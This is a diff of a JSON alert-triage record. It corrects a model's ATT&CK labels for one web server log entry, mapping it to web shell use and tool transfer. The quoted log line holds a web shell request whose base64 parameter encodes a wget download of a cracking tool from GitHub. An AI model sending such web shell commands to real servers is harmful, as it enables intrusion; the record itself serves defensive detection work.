@@ -1,21 +1,55 @@
 {
   "event_id": "716b29c6dc8c9ea422bdaa71e1ac5d7758850a883c886add6718506a869e925a",
   "alert_id": "716b29c6dc8c9ea422bdaa71e1ac5d7758850a883c886add6718506a869e925a",
-  "status": "suggested",
+  "status": "supported",
   "techniques": [
     {
+      "id": "T1505.003",
+      "name": "Web Shell",
+      "reason": "The request invokes the uploaded PHP endpoint with an encoded command. This is use of the existing web shell.",
       "evidence": [
         {
           "field": "event_message",
-          "quote": "10.132.56.81 - - [23/Jan/2022:12:13:45 +0000] \"GET /wp-content/uploads/2022/01/hzclekfpog-1642939939.1495.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506737 \"-\" \"python-requests/2.27.1\""
+          "quote": "/wp-content/uploads/2022/01/hzclekfpog-1642939939.1495.php"
+        },
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
         }
-      ],
-      "id": "T1190",
-      "reason": "The event message shows an HTTP GET request for a PHP file with a suspicious, high-entropy name in a public uploads directory, accessed by an automated tool. This matches the technique of attempting to exploit a public-facing web application.",
-      "name": "Exploit Public-Facing Application"
+      ]
+    },
+    {
+      "id": "T1071.001",
+      "name": "Web Protocols",
+      "reason": "The HTTP query parameter carries a command to the remote shell. Decoding the parameter identifies the requested operation.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "HTTP/1.1"
+        }
+      ]
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "reason": "The decoded request directs the compromised host to download an external tool archive. The server access log establishes the request, not completion of the transfer.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "NoY3JhY2svYXJjaGl"
+        }
+      ]
     }
   ],
-  "note": "The alert shows an HTTP GET request for a PHP file in a web server's uploads directory, with a suspicious high-entropy filename and a query parameter containing a base64-encoded value. The user agent is 'python-requests/2.27.1', suggesting automated/scripted access. The event message is the only field with actionable evidence. There is no direct evidence of successful exploitation, only an attempt to access a potentially malicious PHP file. No evidence of credential access, lateral movement, or persistence is present. The context is limited to a single web request log entry.",
+  "note": "URL and Base64 decoding of the captured parameter identifies the requested command. HTTP status records the web response and does not establish command success.",
   "calls": [
     {
       "attempt": 1,
@@ -114,7 +148,7 @@
       "latency_seconds": 2.83
     }
   ],
-  "review_status": "pending_human_review",
+  "review_status": "evidence_reviewed",
   "is_ground_truth": false,
   "input_sha256": "65a372f2871440707b47c819a413d956c5d44e1fd954a3f83e853d910f443cd9",
   "started_at": "2026-11-08T03:30:41.095215+00:00",
@@ -166,5 +200,34 @@
   "review_candidates": [
     "T1190"
   ],
-  "latency_seconds": 9.783
+  "latency_seconds": 9.783,
+  "model_assessment": {
+    "status": "suggested",
+    "techniques": [
+      {
+        "evidence": [
+          {
+            "field": "event_message",
+            "quote": "10.132.56.81 - - [23/Jan/2022:12:13:45 +0000] \"GET /wp-content/uploads/2022/01/hzclekfpog-1642939939.1495.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506737 \"-\" \"python-requests/2.27.1\""
+          }
+        ],
+        "id": "T1190",
+        "reason": "The event message shows an HTTP GET request for a PHP file with a suspicious, high-entropy name in a public uploads directory, accessed by an automated tool. This matches the technique of attempting to exploit a public-facing web application.",
+        "name": "Exploit Public-Facing Application"
+      }
+    ],
+    "note": "The alert shows an HTTP GET request for a PHP file in a web server's uploads directory, with a suspicious high-entropy filename and a query parameter containing a base64-encoded value. The user agent is 'python-requests/2.27.1', suggesting automated/scripted access. The event message is the only field with actionable evidence. There is no direct evidence of successful exploitation, only an attempt to access a potentially malicious PHP file. No evidence of credential access, lateral movement, or persistence is present. The context is limited to a single web request log entry."
+  },
+  "evidence_review": {
+    "reviewer": "OpenAI Codex",
+    "reviewed_on": "2026-12-03",
+    "observations": [
+      "/wp-content/uploads/2022/01/hzclekfpog-1642939939.1495.php",
+      "wp_meta=WyJ3Z2V0IiwgIm",
+      "NoY3JhY2svYXJjaGl"
+    ],
+    "ait_event_labels": [
+      "webshell_cmd"
+    ]
+  }
 }
